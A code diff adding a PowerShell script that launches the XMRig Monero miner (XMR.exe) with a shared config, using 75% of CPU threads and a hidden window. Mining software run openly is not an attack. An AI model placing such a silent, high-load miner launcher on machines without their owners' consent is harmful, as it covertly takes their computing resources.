@@ -1,0 +1,25 @@
+$ErrorActionPreference = "Stop"
+
+$AppDir = $PSScriptRoot
+$RepoDir = Split-Path -Parent $AppDir
+$XMRig = Join-Path $AppDir "XMR.exe"
+$Config = Join-Path $RepoDir "config\config.json"
+
+if (-not (Test-Path -LiteralPath $XMRig)) {
+    Write-Error "XMR.exe was not found in $AppDir"
+    exit 1
+}
+
+if (-not (Test-Path -LiteralPath $Config)) {
+    Write-Error "Shared config.json was not found at $Config"
+    exit 1
+}
+
+$TotalThreads = [Environment]::ProcessorCount
+$Percentage = 75
+$UseThreads = [Math]::Max(1, [Math]::Floor($TotalThreads * $Percentage / 100))
+
+Start-Process -FilePath $XMRig `
+    -ArgumentList @("-c", "`"$Config`"", "-t", "$UseThreads") `
+    -WorkingDirectory $AppDir `
+    -WindowStyle Hidden
